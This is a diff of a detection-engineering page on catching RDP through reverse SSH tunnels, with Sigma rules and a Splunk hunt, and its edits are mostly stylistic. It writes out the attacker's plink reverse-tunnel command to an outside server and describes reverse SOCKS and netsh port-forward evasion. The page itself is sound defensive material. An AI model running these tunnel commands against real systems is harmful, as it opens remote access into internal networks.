@@ -13,9 +13,9 @@ attack: ["T1572", "T1021.001"]
 
 ## The attack
 
-A compromised workstation behind NAT cannot accept an inbound RDP connection from the internet, so the operator makes the workstation dial out instead. `plink.exe -ssh -P 443 -R 13389:127.0.0.1:3389 tunnel@203.0.113.10` opens an SSH session to their server and publishes the workstation's RDP port there. They then connect their RDP client to `127.0.0.1:13389` on their own server, and the session arrives on the workstation from the far end of the tunnel, which is the workstation itself. Windows OpenSSH does the same with `ssh.exe -R`, and since Windows 10 1809 that binary is signed by Microsoft and already installed.
+A compromised workstation behind NAT can't accept an inbound RDP connection from the internet, so the operator makes the workstation dial out instead. `plink.exe -ssh -P 443 -R 13389:127.0.0.1:3389 tunnel@203.0.113.10` opens an SSH session to their server and publishes the workstation's RDP port there. They then connect their RDP client to `127.0.0.1:13389` on their own server, and the session arrives on the workstation from the far end of the tunnel, which is the workstation itself. Windows OpenSSH does the same with `ssh.exe -R`, and since Windows 10 1809 that binary is signed by Microsoft and already installed.
 
-Event 4624 on the workstation records that logon with `LogonType` `10` (RemoteInteractive) and `IpAddress` `127.0.0.1`, or `::1` when the tunnel resolved `localhost` to IPv6. An RDP session from another host does not carry a loopback address, so this event catches plink, OpenSSH, chisel and other tunnels that forward to loopback. An operator who forwards to the workstation's own LAN address instead, as in `-R 13389:10.20.30.40:3389`, gets a logon from `10.20.30.40`, which the hunt at the end of this page looks for.
+Event 4624 on the workstation records that logon with `LogonType` `10` (RemoteInteractive) and `IpAddress` `127.0.0.1`, or `::1` when the tunnel resolved `localhost` to IPv6. An RDP session from another host doesn't carry a loopback address, so this event catches plink, OpenSSH, chisel and other tunnels that forward to loopback. An operator who forwards to the workstation's own LAN address instead, as in `-R 13389:10.20.30.40:3389`, gets a logon from `10.20.30.40`, which the hunt at the end of this page looks for.
 
 ## Common rule failures
 
@@ -46,7 +46,7 @@ The rule misses the IPv6 tunnel and alerts on a console logon. Before reading on
 
 ## How to fix it
 
-Interactive console logons also report `127.0.0.1`, so the rule needs `LogonType` `10` to mean RDP. The `cidr` modifier covers the whole `127.0.0.0/8` range, because a tunnel can target `127.0.0.2` as easily as `127.0.0.1`, and a second value covers `::1`. The `kusto@azure_monitor` tab shows the range becoming `ipv4_is_in_range`, which is worth checking in your own backend because some convert it to a `127.*` wildcard instead.
+Interactive console logons also report `127.0.0.1`, so the rule needs `LogonType` `10` to mean RDP. The `cidr` modifier covers the whole `127.0.0.0/8` range, because a tunnel can target `127.0.0.2` as easily as `127.0.0.1`, and a second value covers `::1`. The `kusto@azure_monitor` tab shows the range becoming `ipv4_is_in_range`, which you should check in your own backend, as some convert it to a `127.*` wildcard instead.
 
 Contoso's platform team reaches the payroll servers through an SSH bastion and forwards RDP to the OpenSSH server running on each one, so those sessions also arrive from loopback. The filter file allows that pattern on those hosts for the admin accounts only.
 
@@ -90,11 +90,11 @@ filter:
   condition: not selection
 ```
 
-SigmaHQ's [RDP over Reverse SSH Tunnel WFP](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/security/win_security_rdp_reverse_tunnel.yml) reaches the same conclusion from the firewall side, with event 5156 for connections between loopback and port 3389. The logon event is the better choice, because it carries the account and most domains audit logons already, while 5156 is one of the noisiest events Windows can write.
+SigmaHQ's [RDP over Reverse SSH Tunnel WFP](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/builtin/security/win_security_rdp_reverse_tunnel.yml) reaches the same conclusion from the firewall side, with event 5156 for connections between loopback and port 3389. You're better off with the logon event, as it carries the account and most domains audit logons already, while 5156 is one of the noisiest events Windows can write.
 
 ## The tunnel command
 
-The process rule catches the tunnel being built, which happens before anyone logs on and sometimes on a host where the logon does not follow. It follows SigmaHQ's [Potential RDP Tunneling Via Plink](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_plink_susp_tunneling.yml) and [Potential RDP Tunneling Via SSH](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_ssh_rdp_tunneling.yml). Operators rename `plink.exe`, so the rule also matches the `OriginalFileName` `Plink` that SigmaHQ's renamed-plink rule uses.
+The process rule catches the tunnel being built, which happens before anyone logs on and sometimes on a host where the logon doesn't follow. It follows SigmaHQ's [Potential RDP Tunneling Via Plink](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_plink_susp_tunneling.yml) and [Potential RDP Tunneling Via SSH](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_ssh_rdp_tunneling.yml). Operators rename `plink.exe`, so the rule also matches the `OriginalFileName` `Plink` that SigmaHQ's renamed-plink rule uses.
 
 ```sigma live targets="splunk,esql@ecs_windows,kusto@microsoft_xdr" focus="6-16"
 title: RDP forwarded through plink or ssh
@@ -126,11 +126,11 @@ level: high
 
 The second selection covers OpenSSH's reverse dynamic forward. Since OpenSSH 7.6, `ssh -R 1080` with no destination opens a SOCKS proxy on the operator's server that exits through the workstation, so they can reach RDP, SMB and anything else on the internal network without naming a port here. A legitimate reverse SOCKS proxy from a Windows client is rare enough to alert on every one.
 
-An operator can forward a different local port to 3389 with `netsh interface portproxy` first, so the tunnel command does not name 3389. SigmaHQ's [RDP Port Forwarding Rule Added Via Netsh.EXE](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_netsh_port_forwarding_3389.yml) covers that step, and the loopback logon rule above catches the session either way.
+An operator can forward a different local port to 3389 with `netsh interface portproxy` first, so the tunnel command doesn't name 3389. SigmaHQ's [RDP Port Forwarding Rule Added Via Netsh.EXE](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_netsh_port_forwarding_3389.yml) covers that step, and the loopback logon rule above catches the session either way.
 
 ## Severity and blind spots
 
-Both rules belong at `high`. The logon rule misses a forward to the workstation's own LAN address, and Sigma cannot compare `IpAddress` with the host's address because 4624 does not record the host's IP. A weekly hunt covers it instead, joining RDP logons to the asset inventory. This hand-written SPL assumes an `asset_ips` lookup with `host` and `ip` columns.
+Both rules belong at `high`. The logon rule misses a forward to the workstation's own LAN address, and Sigma can't compare `IpAddress` with the host's address because 4624 doesn't record the host's IP. A weekly hunt covers it instead, joining RDP logons to the asset inventory. This hand-written SPL assumes an `asset_ips` lookup with `host` and `ip` columns.
 
 ```text
 index=wineventlog EventCode=4624 Logon_Type=10
